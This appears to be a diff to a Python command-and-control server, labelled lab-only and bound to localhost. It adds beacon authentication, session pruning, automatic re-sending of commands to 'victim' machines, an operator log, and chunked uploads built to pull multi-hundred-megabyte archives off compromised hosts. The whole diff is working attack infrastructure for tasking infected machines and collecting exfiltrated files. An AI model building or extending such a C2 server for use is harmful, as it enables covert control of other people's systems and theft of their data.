@@ -11,6 +11,7 @@ Lab only: binds 127.0.0.1 and uses a fixed token.
 import argparse
 import base64
 import hashlib
+import hmac
 import io
 import json
 import os
@@ -37,6 +38,11 @@ def _token() -> str:
 
 TOKEN = _token()
 PORT = int(os.getenv("LAB_C2_PORT", "8790"))
+SECRET = os.getenv("LAB_C2_SECRET", "lab-dev-secret-change-me")
+SESSION_KEY = hmac.new(SECRET.encode(), b"lab-beacon-v1", hashlib.sha256).hexdigest()[:32]
+SESSION_TTL = float(os.getenv("LAB_C2_TTL", "86400"))
+SESSION_MAX = int(os.getenv("LAB_C2_MAX_SESSIONS", "400"))
+RESEND_AFTER = float(os.getenv("LAB_C2_RESEND", "90"))
 STATE = pathlib.Path(__file__).resolve().parent / "c2.state.json"
 HERE = pathlib.Path(__file__).resolve().parent
 
@@ -78,6 +84,66 @@ def load_state() -> None:
         seq = int(blob.get("seq") or 0)
 
 
+def log(line: str) -> None:
+    """Durable operator log: journald is not always present on the host."""
+    stamp = time.strftime("%Y-%m-%d %H:%M:%S")
+    try:
+        (HERE / "logs").mkdir(exist_ok=True)
+        with open(HERE / "logs" / "c2.log", "a", encoding="utf-8") as fh:
+            fh.write(f"{stamp} {line}\n")
+    except Exception:
+        pass
+
+
+def prune_sessions() -> None:
+    """Drop stale sessions so anonymous traffic cannot grow memory forever."""
+    now = time.time()
+    with lock:
+        dead = [v for v, info in sessions.items()
+                if now - float((info or {}).get("last_seen") or 0) > SESSION_TTL]
+        for v in dead:
+            sessions.pop(v, None)
+            queues.pop(v, None)
+        if len(sessions) > SESSION_MAX:
+            keep = sorted(sessions, key=lambda v: sessions[v].get("last_seen", 0),
+                          reverse=True)[:SESSION_MAX]
+            for v in list(sessions):
+                if v not in keep:
+                    sessions.pop(v, None)
+                    queues.pop(v, None)
+
+
+def resend_stale() -> None:
+    """Re-queue a task the beacon took but never acknowledged.
+
+    The beacon may die between receiving a command and posting its result;
+    without this the operator waits forever and the work is lost."""
+    now = time.time()
+    changed = False
+    with lock:
+        for vid, items in list(queues.items()):
+            for item in items:
+                sent = float(item.get("sent_at") or 0)
+                done = (results.get(str(item.get("sid"))) or {}).get("done")
+                if (sent and not done and now - sent > RESEND_AFTER
+                        and item.get("attempts", 1) < 4):
+                    item["sent_at"] = 0
+                    item["attempts"] = int(item.get("attempts", 1)) + 1
+                    changed = True
+    if changed:
+        save_state()
+
+
+def sweeper() -> None:
+    while True:
+        time.sleep(20)
+        try:
+            prune_sessions()
+            resend_stale()
+        except Exception:
+            pass
+
+
 def latest_victim() -> str | None:
     with lock:
         if not sessions:
@@ -90,8 +156,9 @@ def push(victim: str, cmd: str) -> str:
     with lock:
         seq += 1
         sid = str(seq)
-        results[sid] = {"done": False, "out": None, "victim": victim, "cmd": cmd}
-        queues[victim].append({"sid": sid, "cmd": cmd})
+        results[sid] = {"done": False, "out": None, "victim": victim,
+                        "cmd": cmd, "created": time.time()}
+        queues[victim].append({"sid": sid, "cmd": cmd, "sent_at": 0, "attempts": 1})
     save_state()
     return sid
 
@@ -324,8 +391,14 @@ class Handler(BaseHTTPRequestHandler):
 
         if q.path == "/task":
             vid = qs.get("victim", ["?"])[0]
+            if (qs.get("k", [""])[0] != SESSION_KEY
+                    and qs.get("token", [""])[0] != TOKEN):
+                return self._send(403, {"error": "bad key"})
+            if not re.fullmatch(r"[0-9a-f]{24}", vid):
+                return self._send(400, {"error": "bad victim"})
             known = vid in sessions
             if not known:
+                log(f"new session {vid} from {qs.get('host', ['?'])[0]}")
                 print(f"[c2] new session {vid} from {qs.get('host', ['?'])[0]}", flush=True)
             with lock:
                 sessions[vid] = {
@@ -336,7 +409,15 @@ class Handler(BaseHTTPRequestHandler):
                     "cwd": qs.get("cwd", ["?"])[0],
                     "last_seen": time.time(),
                 }
-                task = queues[vid].pop(0) if queues[vid] else None
+                # A task stays in the queue until its result arrives, so a
+                # beacon that dies mid-command gets it again.
+                task = None
+                for item in queues[vid]:
+                    if not item.get("sent_at"):
+                        item["sent_at"] = time.time()
+                        item["attempts"] = int(item.get("attempts", 1))
+                        task = {"sid": item["sid"], "cmd": item["cmd"]}
+                        break
             if task:
                 save_state()
             return self._send(200, task or {})
@@ -353,7 +434,11 @@ class Handler(BaseHTTPRequestHandler):
             vid = qs.get("victim", [None])[0] or latest_victim()
             if not vid:
                 return self._send(200, {"sessions": {}, "error": "no victim yet"})
-            return self._send(200, {"sessions": sessions, "victim": vid})
+            return self._send(200, {
+                "sessions": sessions,
+                "victim": vid,
+                "queue": queues.get(vid) or [],
+            })
 
         if q.path == "/health":
             with lock:
@@ -383,32 +468,68 @@ class Handler(BaseHTTPRequestHandler):
                 return self._send(403, {"error": "bad token"})
             name = "".join(c for c in qs.get("name", ["up"])[0] if c.isalnum() or c in "._-") or "up"
             ext = "".join(c for c in qs.get("ext", ["bin"])[0] if c.isalnum()) or "bin"
+            up = HERE / "uploads"
+            up.mkdir(exist_ok=True)
+
+            # Chunked upload: large files arrive as part=0..total-1 and are
+            # assembled here. Without this a multi-hundred-MB archive is
+            # simply refused by the beacon's size guard.
+            part = qs.get("part", [None])[0]
+            if part is not None:
+                try:
+                    idx = int(part)
+                    total = int(qs.get("total", ["1"])[0])
+                except ValueError:
+                    return self._send(400, {"error": "bad part"})
+                key = re.sub(r"[^A-Za-z0-9]", "", qs.get("victim", ["x"])[0])[:24]
+                tmp = up / f".{key}_{name}.{ext}.part"
+                with open(tmp, "ab") as fh:
+                    fh.write(raw)
+                if idx + 1 < total:
+                    return self._send(200, {"ok": True, "part": idx, "received": len(raw)})
+                fn = f"misa_{time.time_ns()}_{name}.{ext}"
+                tmp.replace(up / fn)
+                size = (up / fn).stat().st_size
+                log(f"upload chunked {fn} {size}B in {total} parts")
+                print(f"[c2] upload {fn} {size}B ({total} parts)", flush=True)
+                return self._send(200, {"ok": True, "file": fn, "bytes": size})
+
             fn = f"misa_{time.time_ns()}_{name}.{ext}"
-            (HERE / "uploads").mkdir(exist_ok=True)
-            (HERE / "uploads" / fn).write_bytes(raw)
+            (up / fn).write_bytes(raw)
+            log(f"upload {fn} {len(raw)}B")
             print(f"[c2] upload {fn} {len(raw)}B", flush=True)
             return self._send(200, {"ok": True, "file": fn, "bytes": len(raw)})
 
         body = json.loads(raw or b"{}")
 
         if q.path == "/result":
+            if (qs.get("k", [""])[0] != SESSION_KEY
+                    and qs.get("token", [""])[0] != TOKEN):
+                return self._send(403, {"error": "bad key"})
             vid = body.get("victim", "?")
             cmd = body.get("cmd", "")
             out = body.get("out", "")
+            sid = str(body.get("sid") or "")
+            log(f"result {vid} sid={sid or '-'} cmd={cmd[:60]!r} bytes={len(out)}")
             print(f"\n[victim {vid}] $ {cmd}\n{out}\n> ", end="", flush=True)
             with lock:
-                hit = None
-                for r in results.values():  # exact command match first
-                    if not r["done"] and r["victim"] == vid and r.get("cmd") == cmd:
-                        hit = r
-                        break
+                hit = results.get(sid) if sid else None
+                if hit is None or hit.get("done"):
+                    hit = None
+                    for r in results.values():  # exact command match first
+                        if not r["done"] and r["victim"] == vid and r.get("cmd") == cmd:
+                            hit = r
+                            break
                 if hit is None:  # fallback: oldest open task for this victim
                     for r in results.values():
                         if not r["done"] and r["victim"] == vid:
                             hit = r
                             break
                 if hit is not None:
-                    hit.update(done=True, out=out, cmd=cmd)
+                    hit.update(done=True, out=out, cmd=cmd, finished=time.time())
+                    q = queues.get(vid) or []
+                    queues[vid] = [i for i in q if str(i.get("sid")) != str(hit.get("sid"))]
+            save_state()
             return self._send(200, {"ok": True})
 
         if q.path == "/op":
@@ -428,6 +549,8 @@ class Handler(BaseHTTPRequestHandler):
 
 def serve() -> None:
     load_state()
+    threading.Thread(target=sweeper, daemon=True).start()
+    log(f"serve pid={os.getpid()} sessions={len(sessions)}")
     print(f"[c2] serving on http://127.0.0.1:{PORT}  sessions={len(sessions)}", flush=True)
     ThreadingHTTPServer(("127.0.0.1", PORT), Handler).serve_forever()
 
